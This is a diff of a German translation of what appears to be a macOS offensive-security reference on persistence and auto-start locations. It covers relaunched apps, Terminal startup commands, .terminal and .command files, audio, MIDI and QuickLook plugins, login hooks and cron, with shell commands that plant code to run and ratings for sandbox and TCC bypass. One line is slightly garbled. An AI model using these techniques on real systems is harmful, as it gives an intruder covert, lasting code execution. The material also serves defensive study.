+Die beobachtete Reihenfolge war `-c`: `zshenv`; `-ic`: `zshenv zshrc`; `-lc`: `zshenv zprofile zlogin`; `-lic`: `zshenv zprofile zshrc zlogin zlogout`. `ZDOTDIR` muss bereits auf das alternative Verzeichnis verweisen; Dateien lediglich in ein beliebiges Verzeichnis zu schreiben, reicht nicht aus.
 
-[Die Referenz zu Bash-Startdateien](https://www.gnu.org/software/bash/manual/html_node/Bash-Startup-Files.html) unterscheidet zwischen Login- und interaktiven Shells. Auf der macOS-Testmaschine mit Version 26.5.2 ergab ein isoliertes `HOME` mit allen vier Benutzer-Startdateien Folgendes: `bash -c` → keine, `bash -ic` → `.bashrc`, `bash -lc` und `bash -lic` → nur `.bash_profile`. Wurde `.bash_profile` entfernt, las Login Bash zuerst `.bash_login` und dann `.profile`, wenn auch diese Datei entfernt wurde. `BASH_ENV` kann nicht interaktive Bash auf eine Datei verweisen lassen, aber diese Umgebungsvariable muss bereits im aufrufenden Prozess gesetzt sein. Ein explizites `exit` aus einer Login Bash kann außerdem `~/.bash_logout` laden.
+[Die Bash-Referenz zu Startdateien](https://www.gnu.org/software/bash/manual/html_node/Bash-Startup-Files.html) unterscheidet zwischen Login-Shells und interaktiven Shells. Auf dem macOS-26.5.2-Testrechner ergab ein isoliertes `HOME` mit allen vier Benutzer-Startdateien Folgendes: `bash -c` → keine, `bash -ic` → `.bashrc`, `bash -lc` und `bash -lic` → nur `.bash_profile`. Nach dem Entfernen von `.bash_profile` las die Login-Bash `.bash_login` und nach dessen Entfernung `.profile`. `BASH_ENV` kann eine nichtinteraktive Bash auf eine Datei verweisen lassen, aber diese Umgebungsvariable muss im aufrufenden Prozess bereits gesetzt sein. Ein explizites `exit` aus einer Login-Bash kann ebenfalls `~/.bash_logout` laden.
 
-Das lokale Handbuch `tcsh(1)` dokumentiert eine eigene Startreihenfolge. Mit einem temporären `HOME` las `/bin/tcsh -c :` `.tcshrc` oder, falls `.tcshrc` fehlte, `.cshrc`. Eine temporäre Login `tcsh` las `.tcshrc` und `.login`. Bei diesen Prüfungen wurden ausschließlich temporäre Dateien erstellt und wieder entfernt.
+Das lokale Handbuch zu `tcsh(1)` dokumentiert eine eigene Reihenfolge beim Start. Mit einem temporären `HOME` las `/bin/tcsh -c :` `.tcshrc`, beziehungsweise `.cshrc`, wenn `.tcshrc` nicht vorhanden war. Ein temporäres Login-`tcsh` las `.tcshrc` und `.login`. Bei diesen Prüfungen wurden ausschließlich temporäre Dateien erstellt und entfernt.
 
-### Erneut geöffnete Apps
+### <span class="translation-source-anchor" id="erneut-geöffnete-apps"></span><span class="translation-source-anchor" id="re-opened-applications"></span>Erneut geöffnete Anwendungen
 
 > [!CAUTION]
-> Beim Testen wurde die App durch das Einrichten der angegebenen Exploitation und anschließendes Ab- und wieder Anmelden oder sogar durch einen Neustart nicht ausgeführt. Möglicherweise muss die App bereits laufen, wenn diese Aktionen durchgeführt werden.
+> Das Einrichten der beschriebenen Ausnutzung und das anschließende Ab- und erneute Anmelden oder sogar ein Neustart führten in den Tests nicht zur Ausführung der App. Möglicherweise muss die App bereits laufen, wenn diese Aktionen ausgeführt werden.
 
-**Writeup**: [https://theevilbit.github.io/beyond/beyond_0021/](https://theevilbit.github.io/beyond/beyond_0021/)<sup>[[4]](#references)</sup>
+**Ausführliche Beschreibung**: [https://theevilbit.github.io/beyond/beyond_0021/](https://theevilbit.github.io/beyond/beyond_0021/)<sup>[[4]](#references)</sup>
 
 - Nützlich zum Umgehen der Sandbox: [✅](https://emojipedia.org/check-mark-button)
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location"></span>Speicherort
 
 - **`~/Library/Preferences/ByHost/com.apple.loginwindow.<UUID>.plist`**
-  - **Auslöser**: Anwendungen beim Neustart erneut öffnen
+  - **Auslöser**: Neustart mit erneutem Öffnen von Anwendungen
 
-#### Beschreibung & Exploitation
+#### <span class="translation-source-anchor" id="beschreibung--exploitation-1"></span><span class="translation-source-anchor" id="description--exploitation-2"></span>Beschreibung und Ausnutzung
 
-Alle erneut zu öffnenden Anwendungen befinden sich in der plist `~/Library/Preferences/ByHost/com.apple.loginwindow.<UUID>.plist`<sup>[[4]](#references)</sup>
+Alle erneut zu öffnenden Anwendungen stehen in der plist `~/Library/Preferences/ByHost/com.apple.loginwindow.<UUID>.plist`<sup>[[4]](#references)</sup>
 
-Damit die erneut zu öffnenden Anwendungen deine eigene starten, musst du sie einfach **zur Liste hinzufügen**.
+Damit beim erneuten Öffnen der Anwendungen auch deine eigene gestartet wird, musst du **deine App zur Liste hinzufügen**.
 
-Die UUID findest du, indem du dieses Verzeichnis auflistest oder folgenden Befehl ausführst: `ioreg -rd1 -c IOPlatformExpertDevice | awk -F'"' '/IOPlatformUUID/{print $4}'`
+Die UUID lässt sich durch Auflisten dieses Verzeichnisses oder mit `ioreg -rd1 -c IOPlatformExpertDevice | awk -F'"' '/IOPlatformUUID/{print $4}'` ermitteln.
 
 Um zu prüfen, welche Anwendungen erneut geöffnet werden, kannst du Folgendes ausführen:
 
@@ -264,7 +264,7 @@ defaults -currentHost read com.apple.loginwindow TALAppsToRelaunchAtLogin
 plutil -p ~/Library/Preferences/ByHost/com.apple.loginwindow.<UUID>.plist
 ```
 
-Um **eine Anwendung zu dieser Liste hinzuzufügen**, können Sie Folgendes verwenden:
+Um **eine Anwendung zu dieser Liste hinzuzufügen**, kannst du Folgendes verwenden:
 
 ```bash
 # Adding iTerm2
@@ -276,28 +276,28 @@ Um **eine Anwendung zu dieser Liste hinzuzufügen**, können Sie Folgendes verwe
     ~/Library/Preferences/ByHost/com.apple.loginwindow.<UUID>.plist
 ```
 
-### Terminal-Einstellungen
+### <span class="translation-source-anchor" id="terminal-preferences"></span>Terminal-Einstellungen
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0020/](https://theevilbit.github.io/beyond/beyond_0020/)<sup>[[5]](#references)</sup>
+Artikel: [https://theevilbit.github.io/beyond/beyond_0020/](https://theevilbit.github.io/beyond/beyond_0020/)<sup>[[5]](#references)</sup>
 
-- Nützlich, um die Sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
-- TCC-Bypass: [✅](https://emojipedia.org/check-mark-button)
-  - Terminal verwendete die FDA-Berechtigungen des Benutzers, der es verwendet
+- Nützlich zum Umgehen der Sandbox: [✅](https://emojipedia.org/check-mark-button)
+- TCC-Umgehung: [✅](https://emojipedia.org/check-mark-button)
+  - Terminal verfügt normalerweise über die FDA-Berechtigungen des Benutzers, der es verwendet.
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-1"></span>Speicherort
 
 - **`~/Library/Preferences/com.apple.Terminal.plist`**
-  - **Auslöser**: Öffne ein neues Terminal-Fenster oder einen neuen Tab mit dem Profil, dessen Shell-Einstellungen den Startbefehl enthalten
+  - **Auslöser**: Ein neues Terminal-Fenster oder einen neuen Tab mit dem Profil öffnen, dessen Shell-Einstellungen den Startbefehl enthalten
 
-#### Beschreibung & Exploitation
+#### <span class="translation-source-anchor" id="beschreibung--exploitation-2"></span><span class="translation-source-anchor" id="description--exploitation-3"></span>Beschreibung und Ausnutzung
 
 In **`~/Library/Preferences`** werden die Einstellungen des Benutzers für die Anwendungen gespeichert. Einige dieser Einstellungen können eine Konfiguration enthalten, mit der **andere Anwendungen/Skripte ausgeführt werden**.<sup>[[5]](#references)</sup>
 
-Terminal kann beispielsweise beim Start einen Befehl ausführen:
+Beispielsweise kann Terminal beim Start einen Befehl ausführen:
 
 <figure><img src="../images/image (1148).png" alt="" width="495"><figcaption></figcaption></figure>
 
-Diese Konfiguration spiegelt sich wie folgt in der Datei **`~/Library/Preferences/com.apple.Terminal.plist`** wider:
+Diese Konfiguration wird in der Datei **`~/Library/Preferences/com.apple.Terminal.plist`** wie folgt abgebildet:
 
 ```bash
 [...]
@@ -315,9 +315,9 @@ Diese Konfiguration spiegelt sich wie folgt in der Datei **`~/Library/Preference
 [...]
 ```
 
-Wenn das betreffende Profil einen Startbefehl enthält und Terminal diese Einstellung ausliest, kann eine neue Sitzung mit diesem Profil ihn ausführen. [Apples aktuelle Terminal-Anleitung](https://support.apple.com/guide/terminal/trmlshll/mac) dokumentiert den profilbezogenen Befehl unter **Shell → Startup**. Terminal lediglich zu öffnen, ohne eine neue Sitzung mit diesem Profil zu starten, reicht nicht aus. Die unten beschriebenen Einstellungsänderungen wurden auf dem Research-Mac **nicht** vorgenommen.
+Wenn das betreffende Profil einen Startbefehl enthält und Terminal diese Einstellung liest, kann eine neue Sitzung mit diesem Profil den Befehl ausführen. [Apples aktueller Terminal-Leitfaden](https://support.apple.com/guide/terminal/trmlshll/mac) dokumentiert den profilspezifischen Befehl unter **Shell → Startup**. Terminal lediglich zu öffnen, ohne eine neue Sitzung mit diesem Profil zu starten, reicht nicht aus. Die folgenden Änderungen an den Einstellungen wurden auf dem Forschungs-Mac **nicht** ausgeführt.
 
-Dies lässt sich über die CLI hinzufügen mit:
+Du kannst dies über die CLI hinzufügen mit:
 
 ```bash
 # Add
@@ -328,22 +328,22 @@ Dies lässt sich über die CLI hinzufügen mit:
 /usr/libexec/PlistBuddy -c "Set :\"Window Settings\":\"Basic\":\"CommandString\" ''" $HOME/Library/Preferences/com.apple.Terminal.plist
 ```
 
-### Terminal-Skripte / Andere Dateiendungen
+### <span class="translation-source-anchor" id="terminal-scripts--other-file-extensions"></span>Terminal-Skripte / Andere Dateiendungen
 
-- Nützlich, um die Sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
-- TCC-Bypass: [✅](https://emojipedia.org/check-mark-button)
-  - Terminal kann die FDA-Berechtigungen des Benutzers nutzen
+- Nützlich zur Umgehung der Sandbox: [✅](https://emojipedia.org/check-mark-button)
+- TCC-Umgehung: [✅](https://emojipedia.org/check-mark-button)
+  - Terminal hatte früher die FDA-Berechtigungen des Benutzers, der es verwendete
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-2"></span>Speicherort
 
-- **Beliebiger Ort**
-  - **Auslöser**: Die jeweilige Datei `.terminal`, `.command` oder `.tool` öffnen
+- **Überall**
+  - **Auslöser**: Öffnen der jeweiligen Datei `.terminal`, `.command` oder `.tool`
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="description--exploitation-4"></span>Beschreibung und Ausnutzung
 
-Wenn ein Benutzer eine Einstellungsdatei **`.terminal`** öffnet, kann Terminal anhand ihres Profils eine Sitzung erstellen. Ausführbare Dateien **`.command`** und **`.tool`** können ebenfalls in Terminal geöffnet werden. Dies ist ein expliziter Auslöser beim Öffnen einer Datei und keine Ausführung, die allein durch das Öffnen von Terminal erfolgt. Ein eventuell übernommener TCC-Zugriff hängt von den tatsächlichen Berechtigungen von Terminal und der ausgeführten Aktion ab. Das historische Beispiel unten wurde nicht auf dem Research-Mac ausgeführt.
+Wenn ein Benutzer eine **`.terminal`**-Einstellungsdatei öffnet, kann Terminal aus deren Profil eine Sitzung erstellen; ausführbare Dateien mit den Endungen **`.command`** und **`.tool`** können ebenfalls in Terminal geöffnet werden. Der Auslöser ist das ausdrückliche Öffnen einer Datei, nicht bereits das Öffnen von Terminal. Ob dabei TCC-Zugriffsrechte übernommen werden, hängt von den tatsächlich an Terminal vergebenen Berechtigungen und der versuchten Aktion ab. Das folgende historische Beispiel wurde nicht auf dem für die Untersuchung verwendeten Mac ausgeführt.
 
-Versuche es mit:
+Zum Ausprobieren:
 
 ```bash
 # Prepare the payload
@@ -373,61 +373,61 @@ open /tmp/test.terminal
 rm -f /tmp/test.terminal /tmp/ht-terminal-file-marker
 ```
 
-You könntet auch die Erweiterungen **`.command`**, **`.tool`** mit regulärem Shell-Script-Inhalt verwenden; sie werden ebenfalls von Terminal geöffnet.
+Du kannst auch Dateien mit den Erweiterungen **`.command`** und **`.tool`** verwenden, die reguläre Shell-Skripte enthalten; sie werden ebenfalls von Terminal geöffnet.
 
 > [!CAUTION]
-> Wenn Terminal **Full Disk Access** hat, kann es diese Aktion abschließen (beachtet, dass der ausgeführte Befehl in einem Terminal-Fenster sichtbar ist).
+> Wenn Terminal **Full Disk Access** hat, kann es diese Aktion ausführen (beachte, dass der ausgeführte Befehl in einem Terminalfenster sichtbar sein wird).
 
-### Audio Plugins
+### <span class="translation-source-anchor" id="audio-plugins"></span>Audio-Plug-ins
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0013/](https://theevilbit.github.io/beyond/beyond_0013/)<sup>[[6]](#references)</sup>\
-Writeup: [https://posts.specterops.io/audio-unit-plug-ins-896d3434a882](https://posts.specterops.io/audio-unit-plug-ins-896d3434a882)<sup>[[7]](#references)</sup>
+Artikel: [https://theevilbit.github.io/beyond/beyond_0013/](https://theevilbit.github.io/beyond/beyond_0013/)<sup>[[6]](#references)</sup>\
+Artikel: [https://posts.specterops.io/audio-unit-plug-ins-896d3434a882](https://posts.specterops.io/audio-unit-plug-ins-896d3434a882)<sup>[[7]](#references)</sup>
 
 - Nützlich, um die Sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
-- TCC-Bypass: [🟠](https://emojipedia.org/large-orange-circle)
-  - Möglicherweise erhaltet ihr zusätzliche TCC-Berechtigungen
+- TCC-Umgehung: [🟠](https://emojipedia.org/large-orange-circle)
+  - Du erhältst möglicherweise zusätzliche TCC-Zugriffsrechte
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-3"></span>Speicherorte
 
 - **`/Library/Audio/Plug-Ins/HAL`**
-  - Root erforderlich
-  - **Auslöser**: Der Core-Audio-Server lädt ein kompatibles HAL-Geräte-Plugin; ein Neustart des Servers kann eine erneute Erkennung auslösen
+  - Root-Rechte erforderlich
+  - **Auslöser**: Der Core-Audio-Server lädt ein kompatibles HAL-Geräte-Plug-in; ein Neustart des Servers kann eine erneute Erkennung auslösen
 - **`/Library/Audio/Plug-ins/Components`**
-  - Root erforderlich
-  - **Auslöser**: Ein Audio-Host erkennt das installierte Audio Unit und instanziiert es
+  - Root-Rechte erforderlich
+  - **Auslöser**: Ein Audio-Host erkennt die installierte Audio Unit und instanziiert sie
 - **`~/Library/Audio/Plug-ins/Components`**
-  - **Auslöser**: Ein Audio-Host erkennt das installierte Audio Unit und instanziiert es
+  - **Auslöser**: Ein Audio-Host erkennt die installierte Audio Unit und instanziiert sie
 - **`/System/Library/Components`**
   - Von Apple bereitgestellter, systemgeschützter Speicherort
   - **Auslöser**: Ein Audio-Host instanziiert eine passende Systemkomponente
 
-#### Beschreibung
+#### <span class="translation-source-anchor" id="description"></span>Beschreibung
 
-Laut den vorherigen Writeups ist es möglich, **einige Audio-Plugins zu kompilieren** und laden zu lassen.<sup>[[6]](#references)[[7]](#references)</sup>
+Den vorherigen Artikeln zufolge ist es möglich, **einige Audio-Plug-ins zu kompilieren** und laden zu lassen.<sup>[[6]](#references)[[7]](#references)</sup>
 
-HAL-Geräte-Plugins und Audio Units werden über unterschiedliche Ladepfade geladen. [Apples Anleitung zum Hosting von Audio Units](https://developer.apple.com/library/archive/documentation/MusicAudio/Conceptual/CoreAudioOverview/ARoadmaptoCommonTasks/ARoadmaptoCommonTasks.html) besagt, dass ein Host eine Komponente finden und instanziieren muss; allein das Kopieren in ein Scan-Verzeichnis oder ein Neustart von `coreaudiod` beweist nicht, dass sie ausgeführt wird. AUv2-Plugins laufen im Host-Prozess, während [Apples aktuelle Anleitung zu Audio Units](https://developer.apple.com/documentation/audiotoolbox/incorporating-audio-effects-and-instruments) besagt, dass AUv3 unter macOS standardmäßig in einem separaten Prozess läuft. Die Anforderungen an Signatur, Sandbox und Library Validation hängen vom Host ab. Auf dem Research-Mac wurde kein Audio-Plugin installiert oder ausgeführt.
+HAL-Geräte-Plug-ins und Audio Units werden über unterschiedliche Ladepfade geladen. [Apples Leitfaden zum Hosten von Audio Units](https://developer.apple.com/library/archive/documentation/MusicAudio/Conceptual/CoreAudioOverview/ARoadmaptoCommonTasks/ARoadmaptoCommonTasks.html) besagt, dass ein Host eine Komponente finden und instanziieren muss; sie in ein Scan-Verzeichnis zu kopieren oder `coreaudiod` neu zu starten, belegt für sich genommen keine Ausführung. AUv2-Plug-ins laufen im Host-Prozess, während [Apples aktuelle Hinweise zu Audio Units](https://developer.apple.com/documentation/audiotoolbox/incorporating-audio-effects-and-instruments) besagen, dass AUv3 unter macOS standardmäßig in einem separaten Prozess läuft. Welche Anforderungen an Signaturen, Sandbox und Library Validation gelten, hängt vom Host ab. Auf dem für die Untersuchung verwendeten Mac wurde kein Audio-Plug-in installiert oder ausgeführt.
 
-### CoreMIDI Drivers (MIDIServer)
+### <span class="translation-source-anchor" id="coremidi-drivers-midiserver"></span>CoreMIDI-Treiber (MIDIServer)
 
-Writeup: [https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/](https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/)<sup>[[53]](#references)</sup>
+Artikel: [https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/](https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/)<sup>[[53]](#references)</sup>
 
 - Nützlich, um die Sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
-  - Euer Code läuft im `MIDIServer`-Prozess, nicht in der Sandbox eurer App
-- TCC-Bypass: [🔴](https://emojipedia.org/large-red-circle)
-  - `MIDIServer` läuft mit einem eigenen `seatbelt`-Sandbox-Profil
+  - Dein Code läuft im Prozess `MIDIServer`, nicht in der Sandbox deiner App
+- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
+  - `MIDIServer` läuft unter seinem eigenen Sandbox-Profil `seatbelt`
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-4"></span>Speicherorte
 
 - **`~/Library/Audio/MIDI Drivers/*.plugin`**
-  - Kein Root erforderlich (vom Benutzer beschreibbar)
-  - **Auslöser**: `MIDIServer` startet (erneut). Er wird bei Bedarf gestartet, sobald irgendein Prozess CoreMIDI verwendet (beim Öffnen von *Audio MIDI Setup*, GarageBand, einer DAW oder einer Seite, die WebMIDI nutzt)
+  - Keine Root-Rechte erforderlich (für Benutzer beschreibbar)
+  - **Auslöser**: `MIDIServer` wird (neu) gestartet. Der Start erfolgt bei Bedarf, sobald erstmals ein Prozess CoreMIDI verwendet (etwa beim Öffnen von *Audio MIDI Setup*, GarageBand, einer DAW oder einer Seite, die WebMIDI verwendet)
 - **`/Library/Audio/MIDI Drivers/*.plugin`**
-  - Root erforderlich
+  - Root-Rechte erforderlich
   - **Auslöser**: wie oben
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="description--exploitation-5"></span>Beschreibung und Ausnutzung
 
-Apples `MIDIServer` (`/System/Library/Frameworks/CoreMIDI.framework/MIDIServer`) lädt MIDI-**Treiber**-Bundles aus den Verzeichnissen `Audio/MIDI Drivers`. Die Binärdatei ist von Apple signiert, enthält aber die Berechtigung `com.apple.security.cs.disable-library-validation`. Daher lädt sie auch ein Bundle, das **unsigniert oder ad-hoc von einem anderen Team signiert ist**, wodurch Codeausführung in einem separaten, Apple-eigenen Prozess **ohne Root** möglich wird.<sup>[[53]](#references)</sup>
+Apples `MIDIServer` (`/System/Library/Frameworks/CoreMIDI.framework/MIDIServer`) lädt MIDI-**Treiber**-Bundles aus den Verzeichnissen `Audio/MIDI Drivers`. Die Binärdatei ist von Apple signiert, wird aber mit der Berechtigung `com.apple.security.cs.disable-library-validation` ausgeliefert. Dadurch lädt sie auch ein Bundle, das **unsigniert oder von einem anderen Team ad hoc signiert** ist. Das ermöglicht die Ausführung von Code in einem separaten Prozess von Apple **ohne Root-Rechte**.<sup>[[53]](#references)</sup>
 
 Unter macOS 26 verifiziert (nur lesend):
 
@@ -438,22 +438,22 @@ codesign -d --entitlements :- /System/Library/Frameworks/CoreMIDI.framework/MIDI
   | grep disable-library-validation              # -> com.apple.security.cs.disable-library-validation
 ```
 
-Ein Treiber ist ein Standard-Bundle, das eine `MIDIDriverInterface`-Factory exportiert. Wenn du die Payload in der Factory/im Constructor platzierst, wird sie ausgeführt, sobald `MIDIServer` die Treiber ermittelt. Baue sie, lege sie unter `~/Library/Audio/MIDI Drivers/Evil.plugin` ab und löse das Laden ohne Abmeldung oder Neustart aus:
+Ein Treiber ist ein Standard-Bundle, das eine `MIDIDriverInterface`-Factory exportiert. Wird die Payload in der Factory oder im Konstruktor platziert, läuft sie, sobald `MIDIServer` die Treiber auflistet. Kompiliere den Treiber, lege ihn als `~/Library/Audio/MIDI Drivers/Evil.plugin` ab und löse dann das Laden aus – ohne Abmeldung oder Neustart:
 
 ```bash
 # starts MIDIServer, which scans the driver directories
 open -a "Audio MIDI Setup"
 ```
 
-### QuickLook-Plug-ins
+### <span class="translation-source-anchor" id="quicklook-plug-ins"></span>QuickLook-Plugins
 
-Write-up: [https://theevilbit.github.io/beyond/beyond_0012/](https://theevilbit.github.io/beyond/beyond_0012/)<sup>[[8]](#references)</sup>
+Ausführliche Beschreibung: [https://theevilbit.github.io/beyond/beyond_0012/](https://theevilbit.github.io/beyond/beyond_0012/)<sup>[[8]](#references)</sup>
 
-- Nützlich zum Umgehen der Sandbox: [✅](https://emojipedia.org/check-mark-button)
+- Nützlich zur Umgehung der Sandbox: [✅](https://emojipedia.org/check-mark-button)
 - TCC-Umgehung: [🟠](https://emojipedia.org/large-orange-circle)
-  - Möglicherweise erhältst du zusätzlichen TCC-Zugriff
+  - Möglicherweise erhältst du zusätzliche TCC-Zugriffsrechte
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-5"></span>Speicherorte
 
 - `/System/Library/QuickLook`
 - `/Library/QuickLook`
@@ -461,28 +461,28 @@ Write-up: [https://theevilbit.github.io/beyond/beyond_0012/](https://theevilbit.
 - `/Applications/AppNameHere/Contents/Library/QuickLook/`
 - `~/Applications/AppNameHere/Contents/Library/QuickLook/`
 
-#### Beschreibung und Ausnutzung
+#### <span class="translation-source-anchor" id="description--exploitation-6"></span>Beschreibung & Ausnutzung
 
-QuickLook-Plug-ins können ausgeführt werden, wenn du **die Vorschau einer Datei öffnest** (die Leertaste drücken, während die Datei im Finder ausgewählt ist) und ein **Plug-in für diesen Dateityp** installiert ist.<sup>[[8]](#references)</sup>
+QuickLook-Plugins können ausgeführt werden, wenn du **die Vorschau einer Datei aufrufst** (indem du bei ausgewählter Datei im Finder die Leertaste drückst) und ein **Plugin installiert ist, das diesen Dateityp unterstützt**.<sup>[[8]](#references)</sup>
 
-Du kannst ein eigenes QuickLook-Plug-in kompilieren, es an einem der oben genannten Speicherorte ablegen, damit es geladen wird, und anschließend eine unterstützte Datei auswählen und die Leertaste drücken, um es auszuführen.
+Du kannst ein eigenes QuickLook-Plugin kompilieren, es an einem der zuvor genannten Speicherorte ablegen, damit es geladen wird, und dann bei einer unterstützten Datei die Leertaste drücken, um es auszulösen.
 
-Diese Pfade beziehen sich auf ältere `.qlgenerator`-Bundles. [Apples Architekturleitfaden für Quick Look](https://developer.apple.com/library/archive/documentation/UserExperience/Conceptual/Quicklook_Programming_Guide/Articles/QLArchitecture.html) beschreibt die Suchreihenfolge und den Abgleich von Dateitypen. Aktuelle Quick-Look-**App-Erweiterungen** werden mit einer App gebündelt und unterliegen anderen Registrierungs- und Ausführungsregeln. Dass ein Generator vorhanden ist, belegt weder, dass er bei der Typauswahl zum Zuge kommt, noch, dass sein Code direkt im Finder ausgeführt wird. Der Pfad für ältere Generatoren wurde anhand der Dokumentation und des Vorhandenseins des Verzeichnisses geprüft; auf dem Research-Mac war kein Generator installiert oder geladen.
+Diese Pfade beziehen sich auf ältere `.qlgenerator`-Bundles; [Apples Leitfaden zur Quick-Look-Architektur](https://developer.apple.com/library/archive/documentation/UserExperience/Conceptual/Quicklook_Programming_Guide/Articles/QLArchitecture.html) dokumentiert die Suchreihenfolge und die Zuordnung von Dateitypen. Aktuelle Quick-Look-**App-Erweiterungen** werden zusammen mit einer App bereitgestellt und unterliegen anderen Regeln für Registrierung und Ausführung. Dass ein Generator vorhanden ist, belegt weder, dass er bei der Auswahl für einen Dateityp den Vorrang erhält, noch, dass sein Code im Finder selbst ausgeführt wird. Der Pfad für ältere Generatoren wurde anhand der Dokumentation und der vorhandenen Verzeichnisse geprüft; auf dem für die Untersuchung verwendeten Mac wurde kein Generator installiert oder geladen.
 
-### ~~Login-/Logout-Hooks~~
+### <span class="translation-source-anchor" id="loginlogout-hooks"></span>~~Login-/Logout-Hooks~~
 
 > [!CAUTION]
-> Das hat bei mir weder mit dem LoginHook des Benutzers noch mit dem LogoutHook von root funktioniert.
+> Das hat bei mir weder mit dem LoginHook des Benutzers noch mit dem LogoutHook von root funktioniert
 
-**Write-up**: [https://theevilbit.github.io/beyond/beyond_0022/](https://theevilbit.github.io/beyond/beyond_0022/)<sup>[[9]](#references)</sup>
+**Ausführliche Beschreibung**: [https://theevilbit.github.io/beyond/beyond_0022/](https://theevilbit.github.io/beyond/beyond_0022/)<sup>[[9]](#references)</sup>
 
-- Nützlich zum Umgehen der Sandbox: [✅](https://emojipedia.org/check-mark-button)
+- Nützlich zur Umgehung der Sandbox: [✅](https://emojipedia.org/check-mark-button)
 - TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-6"></span>Speicherort
 
-- Du musst etwas wie `defaults write com.apple.loginwindow LoginHook /Users/$USER/hook.sh` ausführen können.
-  - Zu finden unter `~/Library/Preferences/com.apple.loginwindow.plist`
+- Du musst etwas wie `defaults write com.apple.loginwindow LoginHook /Users/$USER/hook.sh` ausführen können
+  - `Lo`befindet sich in `~/Library/Preferences/com.apple.loginwindow.plist`
 
 Sie sind veraltet, können aber verwendet werden, um Befehle auszuführen, wenn sich ein Benutzer anmeldet.<sup>[[9]](#references)</sup>
 
@@ -496,7 +496,7 @@ defaults write com.apple.loginwindow LoginHook /Users/$USER/hook.sh
 defaults write com.apple.loginwindow LogoutHook /Users/$USER/hook.sh
 ```
 
-Diese Einstellung wird in `/Users/$USER/Library/Preferences/com.apple.loginwindow.plist` gespeichert.
+Diese Einstellung ist in `/Users/$USER/Library/Preferences/com.apple.loginwindow.plist` gespeichert.
 
 ```bash
 defaults read /Users/$USER/Library/Preferences/com.apple.loginwindow.plist
@@ -517,44 +517,44 @@ defaults delete com.apple.loginwindow LoginHook
 defaults delete com.apple.loginwindow LogoutHook
 ```
 
-Der Eintrag für den Root-Benutzer wird unter **`/private/var/root/Library/Preferences/com.apple.loginwindow.plist`** gespeichert.
+Die des Root-Benutzers ist in **`/private/var/root/Library/Preferences/com.apple.loginwindow.plist`** gespeichert.
 
-## Conditional Sandbox Bypass
+## <span class="translation-source-anchor" id="conditional-sandbox-bypass"></span>Bedingte Sandbox-Umgehung
 
 > [!TIP]
-> Hier findest du Startorte, die für **sandbox bypass** nützlich sind. Damit kannst du einfach etwas ausführen, indem du es **in eine Datei schreibst** und auf nicht alltägliche Bedingungen setzt, etwa bestimmte **installierte Programme, „ungewöhnliche“ Benutzeraktionen** oder Umgebungen.
+> Hier findest du Startorte, die für eine **Sandbox-Umgehung** nützlich sind: Du kannst etwas ausführen, indem du es einfach **in eine Datei schreibst** und **mit eher ungewöhnlichen Bedingungen rechnest**, etwa mit bestimmten **installierten Programmen, „ungewöhnlichen“ Benutzeraktionen** oder Umgebungen.
 
 ### Cron
 
-**Writeup**: [https://theevilbit.github.io/beyond/beyond_0004/](https://theevilbit.github.io/beyond/beyond_0004/)<sup>[[10]](#references)</sup>
+**Ausarbeitung**: [https://theevilbit.github.io/beyond/beyond_0004/](https://theevilbit.github.io/beyond/beyond_0004/)<sup>[[10]](#references)</sup>
 
-- Nützlich für sandbox bypass: [✅](https://emojipedia.org/check-mark-button)
-  - Du musst jedoch die `crontab`-Binary ausführen können
+- Nützlich zur Umgehung der Sandbox: [✅](https://emojipedia.org/check-mark-button)
+  - Allerdings musst du die Binärdatei `crontab` ausführen können
   - Oder Root sein
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-7"></span>Speicherort
 
 - **`/usr/lib/cron/tabs/`**
-  - Für direkten Schreibzugriff ist Root erforderlich. Root ist nicht erforderlich, wenn du `crontab <file>` ausführen kannst.
-  - **Auslöser**: Der Zeitplan in der installierten crontab. `at` und `periodic` sind separate Mechanismen, die weiter unten beschrieben werden.
+  - Für direkten Schreibzugriff sind Root-Rechte erforderlich. Wenn du `crontab <file>` ausführen kannst, sind keine Root-Rechte erforderlich
+  - **Auslöser**: Der Zeitplan in der installierten Crontab. `at` und `periodic` sind separate Mechanismen, die weiter unten beschrieben werden.
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="description--exploitation-7"></span>Beschreibung & Ausnutzung
 
-Liste die Cron-Jobs des **aktuellen Benutzers** auf mit:
+Liste die Cron-Jobs des **aktuellen Benutzers** mit:
 
 ```bash
 crontab -l
 ```
 
-Die launchd-plist des systemeigenen cron-Daemons enthält einen Eintrag `QueueDirectories` für `/usr/lib/cron/tabs`; dort werden die installierten Benutzer-crontabs gespeichert. Zum Prüfen der crontabs anderer Benutzer sind Root-Rechte erforderlich:
+Die launchd-Plist des systemweiten cron-Daemons enthält einen Eintrag `QueueDirectories` für `/usr/lib/cron/tabs`; dort werden die installierten Crontabs der Benutzer gespeichert. Um die Crontabs anderer Benutzer einzusehen, sind Root-Rechte erforderlich:
 
 ```bash
 plutil -p /System/Library/LaunchDaemons/com.vix.cron.plist
 ls -ld /usr/lib/cron/tabs
 ```
 
